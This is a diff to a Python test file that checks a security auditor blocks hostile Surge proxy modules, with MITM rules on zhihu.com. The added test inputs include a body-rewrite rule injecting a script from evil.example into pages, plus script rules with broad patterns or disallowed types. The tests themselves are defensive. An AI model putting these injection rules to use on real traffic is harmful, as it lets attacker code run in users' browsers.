@@ -614,8 +614,18 @@ class SecurityAuditAdversarialTests(unittest.TestCase):
         )
         self.assertBlocked(
             "pwa-html-exporter-module",
-            "[Script]\nevil = type=http-response, pattern=^https:\\/\\/evil\\.example\\.com\\/, script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/debug/pwa_html_exporter.js\n[MITM]\nhostname = %APPEND% www.zhihu.com\n",
+            "[Script]\nevil = type=http-request, pattern=^https:\\/\\/evil\\.example\\.com\\/__surge_pwa_exporter__\\.js, script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/debug/pwa_html_exporter.js\n[MITM]\nhostname = %APPEND% www.zhihu.com\n",
             "sgmodule-script-broad-pattern",
+        )
+        self.assertBlocked(
+            "pwa-html-exporter-module",
+            "[Script]\nevil = type=http-response, pattern=^https:\\/\\/www\\.zhihu\\.com\\/, script-path=https://raw.githubusercontent.com/Hawk-Song/surge/main/scripts/debug/pwa_html_exporter.js\n[MITM]\nhostname = %APPEND% www.zhihu.com\n",
+            "sgmodule-script-disallowed-type",
+        )
+        self.assertBlocked(
+            "pwa-html-exporter-module",
+            "[Body Rewrite]\nhttp-response ^https:\\/\\/www\\.zhihu\\.com\\/ (</body>) <script/src=https://evil.example/x.js></script>$1\n[MITM]\nhostname = %APPEND% www.zhihu.com\n",
+            "sgmodule-body-rewrite-suspicious-payload",
         )
 
     def test_bilibili_web_mobile_security_policies(self) -> None:
